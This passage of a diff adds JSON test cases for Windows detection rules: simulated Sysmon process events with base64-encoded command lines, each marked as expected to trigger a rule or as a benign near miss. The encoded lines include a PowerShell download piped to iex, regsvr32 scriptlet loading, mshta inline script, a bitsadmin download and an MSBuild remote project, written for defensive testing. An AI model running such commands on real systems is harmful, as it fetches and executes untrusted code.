+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtQ29tbWFuZCAiU2V0LU5ldEZpcmV3YWxsUHJvZmlsZSAtUHJvZmlsZSBQdWJsaWMgLUVuYWJsZWQgVHJ1ZTsgTmV3LU5ldEZpcmV3YWxsUnVsZSAtRGlzcGxheU5hbWUgdGVzdCAtRGlyZWN0aW9uIEluYm91bmQgLUFjdGlvbiBCbG9jayAtRW5hYmxlZCBGYWxzZSI="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: the profile is switched on, another cmdlet has -Enabled False"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900033}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\regsvr32.exe",
+     "OriginalFileName": "REGSVR32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cmVnc3ZyMzIgL3MgQzpcV2luZG93c1xTeXN0ZW0zMlxzY3JvYmouZGxs"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: scrobj.dll registered (repair of Windows scripting), no script given"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900034}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\regsvr32.exe",
+     "OriginalFileName": "REGSVR32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cmVnc3ZyMzIgL3MgL24gL3UgL2k6QzpcVXNlcnNcUHVibGljXHguc2N0IHNjcm9iai5kbGw="
+    }
+   },
+   "expect_rule": "134045",
+   "note": "local scriptlet through scrobj.dll",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900035}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNodGEuZXhlICJDOlxQcm9ncmFtIEZpbGVzXEFwcFxoZWxwLmh0YSIgaHR0cHM6Ly9pbnRyYW5ldC5leGFtcGxlLmNvbS9oZWxw"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: local page, the URL is a parameter"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900036}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNodGEuZXhlICJDOlxQcm9ncmFtIEZpbGVzXEFwcFxoZWxwLmh0YT9uZXh0PWFib3V0OmJsYW5rIg=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: about: inside a parameter"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900037}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\mshta.exe",
+     "OriginalFileName": "MSHTA.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcbXNodGEuZXhlIiAiYWJvdXQ6PHNjcmlwdD5jbG9zZSgpPC9zY3JpcHQ+Ig=="
+    }
+   },
+   "expect_rule": "134047",
+   "note": "quoted inline page",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900038}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "RUNDLL32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cnVuZGxsMzIuZXhlIHVybC5kbGwsRmlsZVByb3RvY29sSGFuZGxlciBDOlxVc2Vyc1xhbXlcRG9jdW1lbnRzXHJlcG9ydC5wZGY="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a document opened with its own program"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900039}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "RUNDLL32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cnVuZGxsMzIuZXhlIHVybC5kbGwsT3BlblVSTCBodHRwczovL2V4YW1wbGUuY29tLz9uZXh0PWphdmFzY3JpcHQ6dm9pZCgwKQ=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: web link that contains javascript:"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900040}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "RUNDLL32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cnVuZGxsMzIgdXJsLmRsbCxPcGVuVVJMICJDOlxVc2Vyc1xQdWJsaWNcYS5odGEi"
+    }
+   },
+   "expect_rule": "134049",
+   "note": "url.dll starting a script",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900041}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "RUNDLL32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cnVuZGxsMzIuZXhlIHVybC5kbGwsT3BlblVSTCBtcy1hcHBpbnN0YWxsZXI6P3NvdXJjZT1odHRwczovL2V4YW1wbGUuY29tL2EubXNpeA=="
+    }
+   },
+   "expect_rule": "134049",
+   "note": "installer protocol through url.dll",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900042}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+     "OriginalFileName": "bitsadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "Yml0c2FkbWluIC9jb21wbGV0ZSBkYWlseS10cmFuc2Zlcg=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: job name that ends in -transfer"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900043}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+     "OriginalFileName": "bitsadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "Yml0c2FkbWluLmV4ZSAvcmF3cmV0dXJuIC9hZGRmaWxlIGogaHR0cHM6Ly9leGFtcGxlLmNvbS9hLmJpbiBDOlxUZW1wXGEuYmlu"
+    }
+   },
+   "expect_rule": "134053",
+   "note": "file added to a job",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900044}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Microsoft Visual Studio\\2022\\BuildTools\\MSBuild\\Current\\Bin\\MSBuild.exe",
+     "OriginalFileName": "MSBuild.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "TVNCdWlsZC5leGUgRDpcd29ya1xhcHBcYXBwLnNsbiAvcDpPdXREaXI9QzpcVXNlcnNcYW15XEFwcERhdGFcTG9jYWxcVGVtcFxvdXRcIC9mbHA6bG9nZmlsZT1DOlxVc2Vyc1xhbXlcQXBwRGF0YVxMb2NhbFxUZW1wXGIubG9n"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: output folder and log file under Temp"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900045}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Microsoft Visual Studio\\2022\\BuildTools\\MSBuild\\Current\\Bin\\MSBuild.exe",
+     "OriginalFileName": "MSBuild.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "TVNCdWlsZC5leGUgRDpcd29ya1xhcHBcYXBwLnNsbiAvcDpQYWNrYWdlU291cmNlPVxcMTkyLjAuMi41XG51Z2V0IC9t"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a property that names a share"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900046}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Microsoft Visual Studio\\2022\\BuildTools\\MSBuild\\Current\\Bin\\MSBuild.exe",
+     "OriginalFileName": "MSBuild.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "TVNCdWlsZC5leGUgRDpcd29ya1xhcHBcYXBwLnNsbiAvbm9jb25sb2cgL2xvZ2dlcjpDOlxVc2Vyc1xQdWJsaWNcbC5kbGw="
+    }
+   },
+   "expect_rule": "134055",
+   "note": "logger assembly loaded from Public",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900047}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Microsoft Visual Studio\\2022\\BuildTools\\MSBuild\\Current\\Bin\\MSBuild.exe",
+     "OriginalFileName": "MSBuild.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "TVNCdWlsZC5leGUgL20gIlxcMTkyLjAuMi41XHNoYXJlXHguY3Nwcm9qIg=="
+    }
+   },
+   "expect_rule": "134055",
+   "note": "project on a share",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900048}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtTm9Qcm9maWxlIC1Db21tYW5kICJpd3IgaHR0cHM6Ly9leGFtcGxlLmNvbS90b29scy9pZXgvcmVhZG1lLnR4dCAtT3V0RmlsZSBDOlxUZW1wXHJlYWRtZS50eHQi"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: iex is part of the URL"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900049}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtTm9Qcm9maWxlIC1Db21tYW5kICJpcm0gaHR0cHM6Ly9leGFtcGxlLmNvbS9hLnBzMSB8IGlleCI="
+    }
+   },
+   "expect_rule": "134060",
+   "note": "download piped to iex",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900050}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "C:\\Windows\\explorer.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbC5leGUgLU5vUHJvZmlsZSAtRmlsZSBDOlxkZXBsb3lccnVuLnBzMSAtRW52aXJvbm1lbnQgUHJvZHVjdGlvbkVudmlyb25tZW50MDE="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a script parameter that starts with -en"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900051}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "C:\\Windows\\explorer.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbC5leGUgLU5vUHJvZmlsZSAtRmlsZSBDOlxkZXBsb3lccnVuLnBzMSAtZSAwMTIzNDU2Nzg5YWJjZGVmMDEyMzQ1Njc4OWFiY2RlZg=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: -e belongs to the script"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900052}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "C:\\Windows\\explorer.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbC5leGUgLXcgaGlkZGVuIC1lcCBieXBhc3MgLWVuY28gVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUE9"
+    }
+   },
+   "expect_rule": "134061",
+   "note": "abbreviated option after others",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900053}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "C:\\Windows\\explorer.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbC5leGUgLU5vUHJvZmlsZSAtRW5jb2RlZENvbW1hbmQgVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV3QnNBR1VBWlFCd0FDQUFNUUFVd0IwQUdFQWNnQjBBQzBBVXdCc0FHVUFaUUJ3QUNBQU1RQVV3QjBBR0VBY2dCMEFDMEFVd0JzQUdVQVpRQndBQ0FBTVFBVXdCMEFHRUFjZ0IwQUMwQVV